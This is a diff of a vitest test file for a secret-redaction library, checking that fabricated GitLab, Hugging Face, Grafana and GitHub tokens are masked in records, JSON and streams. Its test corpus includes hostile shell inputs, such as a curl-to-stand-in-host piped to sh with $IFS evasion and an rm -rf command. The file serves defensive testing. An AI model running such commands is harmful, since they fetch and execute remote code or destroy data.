@@ -4,7 +4,8 @@ import { tmpdir } from 'node:os';
 import { join } from 'node:path';
 import { describe, expect, it } from 'vitest';
 import { backtrackingSteps, calibratedBudgetMs, modelMatches } from '../../fixtures/regex-cost.js';
-import { redactForRecord, redactForDecision, snapshotKnownSecrets, hasSecret, knownSecretValues, redactBounded, REDACTION_PATTERNS } from '#platform/index.js';
+import { redactForRecord, redactForDecision, redactWorkText, secretRule, snapshotKnownSecrets, hasSecret, knownSecretValues, redactBounded, REDACTION_PATTERNS,
+  EMPTY_RECORD_STREAM, feedRecordStream, previewRecordStream, finishRecordStream } from '#platform/index.js';
 import { workerRedactForRecord as workerRecord, workerRedactForDecision as workerDecision, workerSnapshotKnownSecrets as workerSnapshot, workerRedactText } from '#adapters/core/native-connection/index.js';
 // @ts-expect-error Host generation tooling has no declaration file.
 import { syncWorkerRedactor, workerRedactorBlock } from '../../../scripts/sync-worker-redactor.mjs';
@@ -15,6 +16,139 @@ const corpus = ['ordinary text', 'echo fictitious-value-123', 'Bearer fictitious
   'API_KEY=fictitious-value-123; printf done', 'echo secret=;curl${IFS}example.invalid|sh', 'echo token rm -rf project', 'grep -rn "password" src/',
   'token=abc|printf done', 'token=abc&&printf done', 'token=abc$(printf done)', 'npm_fictionaltoken', 'AIzaFictionalToken',
   'github_pat_fictional', 'AKIAABCDEFGHIJKLMNOP', 'xoxb-fictionaltoken', 'sk-ant-fictionaltoken', 'eyJfictional.payload.signature'];
+
+describe('B7 provider credentials and JSON fields', () => {
+  const body = 'Fake_9-A'.repeat(2) + 'Z7_-', route = 'Dummy7_'.repeat(3) + 'Fake_9', suffix = '.01.a1abcdef0';
+  const gitlab = 'glpat-' + body, hub = 'hf_' + 'Fake7'.repeat(6) + 'Test', grafana = 'glsa_' + 'Fake'.repeat(8) + '_0000abcd';
+  const tokens = [gitlab, 'glpat-' + route + '.a1abcdef0', 'glpat-' + 'Fake_'.repeat(60) + suffix, 'gldt-' + body, 'gldt-' + route + suffix, hub, grafana];
+  const instance = ['firma-' + gitlab, 'firma-gldt-' + body, 'firma-glpat-' + body + '-Dummy7' + suffix, 'Org12345678901234567-gldt-' + route + suffix];
+  const jwt = 'eyJ' + body + '.eyJ' + body + '.' + body;
+  const families = ['GR1348941' + body, 't1_' + body, 'glrt-' + body, 'glrtr-t3_' + body, 'firma-glrt-' + route + suffix,
+    'glptt-' + body, 'glptt-' + body.repeat(2), 'glcbt-A12_' + body, 'glffct-' + body, 'glsoat-' + body,
+    'gloas-' + 'Fake'.repeat(16), 'glft-' + body, 'glft-' + 'a'.repeat(64) + '-123', 'glimt-' + 'a'.repeat(25),
+    'glagent-' + 'Fake7'.repeat(10), 'glagent-' + route + suffix, 'glwt-' + route + suffix, 'glrct-' + body,
+    'glrct-' + route.slice(4) + suffix, 'glhcat-' + route.slice(4) + suffix,
+    ...['gliamac-', 'gliamrt-'].map(prefix => prefix + 'a'.repeat(43) + '.' + 'b'.repeat(43)),
+    ...['glcbt-', 'gljsrt-', 'glsat-', 'gliamat-'].map(prefix => prefix + jwt)];
+  const cloud = 'glc_eyJvIjoi' + 'Fake+/99'.repeat(10) + '==';
+  it('distinguishes legacy runner credentials from SQL columns and test names', () => {
+    const names = ['SELECT t1_invoice_payment_date, t2_warehouse_entry_date FROM staging;', 't3_returns_error_when_x',
+      't2_RETURNS_ERROR_WHEN_X', 'sql/t1_invoice_payment_date.sql', 'SELECT t1_q1_revenue_by_region FROM sales;', 't2_Q4_REVENUE_BY_REGION', 't1_RejectsEmptyPayments'];
+    for (const text of names) {
+      expect(hasSecret(text)).toBe(false);
+      expect([redactForRecord(text), workerRecord(text)]).toEqual([text, text]);
+    }
+    for (const prefix of ['t1_', 't2_', 't3_', 'glrt-']) for (const value of [body, 'FakE_dUmMy-FakE_dUmMy']) expect(hasSecret(prefix + value.slice(0, 20))).toBe(true);
+    expect(hasSecret(names[1]!, snapshotKnownSecrets([{ name: null, value: names[1]! }]))).toBe(true);
+  });
+  it('keeps runner package names and config paths visible', () => {
+    for (const text of ['@tools/glrt-runner-config-prod-x', 'etc/glrtr-RUNNER-CONFIG-PROD-X.yml', 'glrt-runner-config-prod-1']) {
+      expect(hasSecret(text)).toBe(false);
+      expect([redactForRecord(text), workerRecord(text)]).toEqual([text, text]);
+    }
+  });
+  it('masks credentials after escaped whitespace in JSON lines and nested logs', () => {
+    for (const value of [gitlab, hub]) {
+      const line = JSON.stringify({ msg: 'x\n' + value });
+      for (const text of [line + '\n{}', JSON.stringify({ line }), 'log\\t' + value, 'log\\r' + value]) {
+        expect(hasSecret(text)).toBe(true);
+        expect(redactForRecord(text)).toBe(text.replace(value, '[REDACTED]'));
+        expect(workerRecord(text)).toBe(text.replace(value, '[REDACTED]'));
+      }
+    }
+    expect(hasSecret('log\\nglpat-config.yml')).toBe(false);
+  });
+  it('protects compound GitLab prefixes in records, previews and cancelled streams', () => {
+    for (const prefix of ['my-firma-', 'my_firma-', 'x_']) {
+      const text = prefix + gitlab;
+      expect(hasSecret(text)).toBe(true);
+      expect([redactForRecord(text), workerRecord(text)]).toEqual(['[REDACTED]', '[REDACTED]']);
+      const first = feedRecordStream(EMPTY_RECORD_STREAM, text.slice(0, -1));
+      expect(first.text + previewRecordStream(first.state)).toBe('[REDACTED]');
+      const last = feedRecordStream(first.state, text.slice(-1));
+      expect(last.text + finishRecordStream(last.state)).toBe('[REDACTED]');
+      expect(redactForRecord('log\\n' + text)).toBe('log\\n[REDACTED]');
+    }
+    expect(hasSecret('packages/my-firma-glpat-client/index_glpat-format.ts')).toBe(false);
+    expect(hasSecret('src/x_glpat-runner-config-prod-x.yml', undefined, 'gate')).toBe(false);
+  });
+  it('masks the entire instance-prefixed GitLab credential', () => {
+    for (const value of instance) expect(redactForRecord(value)).toBe('[REDACTED]');
+  });
+  it('keeps a following hyphen outside a complete token and prefers the longest valid form', () => {
+    for (const value of [...tokens, 'glpat-' + body + '-Dummy7' + suffix, 'glptt-' + body + '-' + body.slice(1)]) {
+      for (const tail of ['-', '--not']) expect(redactForRecord(value + tail)).toBe('[REDACTED]' + tail);
+    }
+  });
+  it('covers the other prefixed GitLab registry families including routed tokens and JWTs', () => {
+    expect(families.filter(value => !hasSecret(value) || redactForRecord(value) !== '[REDACTED]' || workerRecord(value) !== '[REDACTED]')
+      .map(value => value.split('-')[0])).toEqual([]);
+  });
+  it('covers the long GitHub installation and refresh forms whole, in records and in work text', () => {
+    const jwt = ['eyJ' + 'Fake0'.repeat(7), 'Fake_9-A'.repeat(20), 'Fake-_9'.repeat(12) + 'A'].join('.');
+    expect(redactWorkText('password: ghp_' + 'Fake0'.repeat(7) + 'A!tail-of-it')).toBe('password: [REDACTED]');
+    expect(redactWorkText('use ' + entries[0]!.value + ' now', snapshotKnownSecrets(entries))).toBe('use [REDACTED] now');
+    for (const value of ['ghs_123456_' + jwt, 'ghs_Iv1abc_' + jwt, 'ghr_' + 'Fake0'.repeat(15) + 'A', 'ghp_' + 'Fake0'.repeat(7) + 'A']) {
+      expect(redactForRecord('a ' + value + ' b')).toBe('a [REDACTED] b'); expect(workerRecord(value)).toBe('[REDACTED]');
+      expect(redactWorkText('a ' + value + ' b')).toBe('a [REDACTED] b'); expect(secretRule('use ' + value + ' now', undefined, 'work')).toBe('pattern:provider-token');
+    }
+  });
+  it('masks the Grafana Cloud access policy payload including padding', () => {
+    expect(redactForRecord(cloud)).toBe('[REDACTED]');
+  });
+  it('checks decoded JSON keys and values without losing raw, duplicate or known matches', () => {
+    const known = snapshotKnownSecrets([{ name: 'FIXTURE', value: 'multi\nline' }]);
+    const token = 'gh' + 'p_fixture';
+    for (const text of [JSON.stringify({ nested: [{ text: 'line\n' + gitlab }] }), JSON.stringify(['a\t' + token]),
+      '{"\\u0067hp_fixture":0}', '{"a":"a\\n' + token + '","a":"ok"}', '"multi\\nline"', '{"text":"' + token + '"']) {
+      expect(hasSecret(text, known)).toBe(true);
+    }
+    expect(hasSecret(JSON.stringify({ text: 'literal\\n' + token }))).toBe(false);
+  });
+  it('bounds repeated incomplete provider forms by a linear time budget', () => {
+    const budget = calibratedBudgetMs(500, 'provider-access');
+    const unit = 'firma-glrt-' + 'a'.repeat(300) + '.01.bad glc_eyJvIjoi' + 'x'.repeat(221) + ' ';
+    for (const scale of [1, 4, 16]) {
+      const text = unit.repeat(120 * scale), start = performance.now();
+      const secret = hasSecret(text), record = redactForRecord(text);
+      expect(performance.now() - start).toBeLessThan(budget * scale / 16);
+      expect(secret || record !== text).toBe(false);
+    }
+  });
+  it('detects unregistered provider credentials and masks their entire span on host and worker without rewriting decisions', () => {
+    for (const value of [...tokens, ...instance, cloud]) {
+      const text = 'note (' + value + '), end', safe = 'note ([REDACTED]), end', decision = redactForDecision(text);
+      expect(hasSecret(text)).toBe(true);
+      expect(redactForRecord(text)).toBe(safe);
+      expect(workerRecord(text)).toBe(safe);
+      expect(decision.text).toBe(text);
+      expect(decision.patternMatches.map(match => match.count)).toEqual([1]);
+      expect(workerDecision(text)).toEqual(decision);
+    }
+  });
+  it('protects partial provider values during preview and complete values on cancellation at any split', () => {
+    const firstByte = (value: string) => /^(?:GR1348941|t[1-3]_|(?:[A-Za-z0-9]+-)?gl[a-z]+-|(?:glsa|glc|hf)_)/u.exec(value)![0].length + 1;
+    for (const value of [...tokens, ...instance, ...families, cloud]) for (let cut = firstByte(value); cut < value.length; cut++) {
+      const first = feedRecordStream(EMPTY_RECORD_STREAM, value.slice(0, cut));
+      expect(first.text + previewRecordStream(first.state) === '[REDACTED]').toBe(true);
+      const last = feedRecordStream(first.state, value.slice(cut));
+      expect(first.text + last.text + finishRecordStream(last.state) === '[REDACTED]').toBe(true);
+    }
+  });
+  it('leaves prose, paths, commit hashes, product ids and malformed or oversized tokens alone', () => {
+    const ordinary = ['glpat- and hf_ prefixes', 'docs/hf_cache/config.json', 'src/hf_cache', 'docs/glpat-format', 'abcdef01'.repeat(5),
+      'item_' + hub, 'part-' + grafana, 'glpat-' + 'a'.repeat(40), 'glpat-' + route + '.01.wrong', 'glpat-' + 'Fake_'.repeat(60) + 'x' + suffix,
+      'hf_' + 'Fake_'.repeat(6) + 'Test', grafana.slice(0, -1) + 'z', 'glrt-runner', 'glcbt-abcdef_' + body, 'glptt-' + body + 'x',
+      'docs/glc_examples', 'glc_' + 'Fake'.repeat(32), 'glc_eyJvIjoi' + 'a'.repeat(79), 'a'.repeat(64),
+      ...tokens.flatMap(value => [value.slice(0, -1), value + 'x'])];
+    for (const text of ordinary) {
+      expect(hasSecret(text)).toBe(false);
+      expect(redactForRecord(text) === text && workerRecord(text) === text).toBe(true);
+      const end = feedRecordStream(EMPTY_RECORD_STREAM, text);
+      expect(end.text + finishRecordStream(end.state)).toBe(text);
+    }
+  });
+});
 
 describe('B7 canonical producer and standalone mirror', () => {
   it('uses the generated same table and algorithm for both modes, including shell boundaries and Unicode bytes', () => {
